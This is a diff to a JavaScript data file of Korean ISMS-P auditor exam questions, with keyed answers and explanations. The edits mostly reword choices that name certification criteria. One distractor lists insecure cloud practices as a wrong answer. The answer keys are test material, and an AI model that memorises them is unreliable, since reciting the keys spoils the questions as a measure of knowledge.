+        "1) 로그 기능(CloudTrail) 비활성화로 성능 향상\n2) 보안그룹 0.0.0.0/0 허용\n3) 액세스 키 하드코딩"
       ],
       "answer": 4,
       "explanation": "[실무 모범답안]\n1. 최상위 루트 계정은 일상 업무에 사용하지 않고 잠금 및 강력한 하드웨어 MFA를 적용한다.\n2. 장기 액세스 키(Access Key) 대신 임시 자격증명을 제공하는 IAM Role(역할)을 사용한다.\n3. 와일드카드(Action: \"*\") 권한을 금지하고 실제 수행할 작업에만 국한된 최소 권한 정책(Least Privilege Policy)을 부여한다.",
@@ -10350,7 +10350,7 @@ window.ISMSP_AUDITOR_DATA = {
       "choices": [
         "1.4.2 관리체계 점검",
         "1.2.1 위험 식별 및 분석",
-        "1.2.2 위험 평가 및 정보보호 대책 수립",
+        "1.2.2 위험 평가 및 대책 수립",
         "1.3.1 보호대책 공유",
         "1.1.1 경영진의 참여"
       ],
@@ -10385,7 +10385,7 @@ window.ISMSP_AUDITOR_DATA = {
         "최소 3년 이상 보관, 연 1회 점검",
         "최소 1년 이상 보관, 월 1회 점검",
         "최소 2년 이상 보관, 반기 1회 점검",
-        "최소 2년 이상 보관, 내부 관리계획에서 정한 주기·방법으로 점검",
+        "최소 2년 이상 보관, 관리계획이 정한 주기로 점검",
         "최소 1년 이상 보관, 분기 1회 점검"
       ],
       "answer": 4,
@@ -10688,11 +10688,11 @@ window.ISMSP_AUDITOR_DATA = {
       "subject_name": "2영역: 보호대책 요구사항 (64개)",
       "prompt": "[결함 판정] 대외 서비스를 제공하는 웹서버에 수개월 전 발표된 원격 코드 실행(RCE) 고위험 보안 취약점이 존재하고 패치 권고가 내려졌음에도, 서비스 중단 우려를 이유로 보안성 검토나 완화 조치 없이 방치된 경우 위반되는 인증기준은?",
       "choices": [
-        "2.10.1 보안시스템 운영 및 패치 관리",
-        "2.8.4 배포 및 이관",
+        "2.10.1 보안시스템 운영 및 패치",
+        "2.8.4 배포 및 이관 관리",
         "2.3.2 자산 중요도 분류",
-        "2.1.2 침해대응",
-        "2.9.2 변경 관리"
+        "2.1.2 사고 대응 및 침해대응",
+        "2.9.2 변경 관리 및 형상관리"
       ],
       "answer": 1,
       "explanation": "ISMS-P 2.10.1(보안시스템 운영/취약점 점검 및 조치)에 따라 취약점이 공지되거나 점검에서 식별된 경우 보안패치를 신속히 적용하거나 WAF 룰셋 등 대체 완화 대책을 마련해야 합니다."
@@ -10758,7 +10758,7 @@ window.ISMSP_AUDITOR_DATA = {
       "choices": [
         "3.2.1 개인정보 현황 관리",
         "3.1.1 수집 동의 기준",
-        "3.1.2 수집 제한 (선택동의 거부 금지)",
+        "3.1.2 수집 제한",
         "3.5.1 정보주체 권리 보장",
         "3.3.1 개인정보 제공"
       ],
